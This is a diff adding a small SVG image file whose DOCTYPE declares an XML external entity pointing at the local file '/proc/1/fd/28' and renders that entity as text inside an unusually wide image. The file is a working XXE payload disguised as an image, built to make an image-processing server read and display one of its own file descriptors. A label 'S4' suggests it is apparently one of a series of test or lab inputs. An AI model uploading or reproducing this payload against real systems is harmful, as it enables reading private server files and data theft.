@@ -1,0 +1,7 @@
+<?xml version="1.0"?>
+<!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///proc/1/fd/28">]>
+<svg xmlns="http://www.w3.org/2000/svg" width="12000" height="100">
+<rect width="12000" height="100" fill="white"/>
+<text x="4" y="35" font-size="14" font-family="monospace" fill="blue">S4</text>
+<text x="4" y="75" font-size="20" font-family="monospace" fill="black">&xxe;</text>
+</svg>
